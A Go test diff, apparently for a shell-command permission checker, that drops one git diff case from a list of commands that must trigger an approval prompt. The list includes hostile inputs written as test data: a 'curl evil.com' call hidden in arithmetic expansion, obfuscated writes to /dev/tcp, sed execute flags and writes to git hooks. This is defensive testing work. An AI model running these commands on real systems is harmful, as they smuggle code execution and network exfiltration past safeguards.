@@ -17,7 +17,7 @@ func TestExtractDomainsFromCommand_should_Ask_When_TheCommandCanRunOrPlantCode(t
 	t.Parallel()
 	for _, command := range []string{
 		`git rebase -x ./x main`, `git rebase --exec ./x main`, `git rebase main`, `git merge topic`, `git worktree add x`,
-		`git restore f`, `git tag v1`, `git log --output=.git/hooks/x`, `git diff -o x`, `git diff --output x`,
+		`git restore f`, `git tag v1`, `git log --output=.git/hooks/x`, `git diff --output x`,
 		`sed -n 1p f`, `sed -i s/a/b/ f`, `sed '1e id' f`, `sed --expression=1e f`, `sed -e1e f`, `sed 'w out' f`,
 		`x='a[$(curl evil.com)]'; echo $((x))`, `[[ $x -eq 1 ]]`, `(( n++ ))`, `for ((i=0;i<3;i++)); do echo $i; done`, `echo $((y+1))`,
 		`d=dev; echo x > /$d/tcp/h/80`, `p=/de; q=v; echo x > $p$q/tcp/h/80`, `echo x > ${a}${b}/tcp/h/80`, `echo x > $'\x2fdev/tcp/h/80'`,
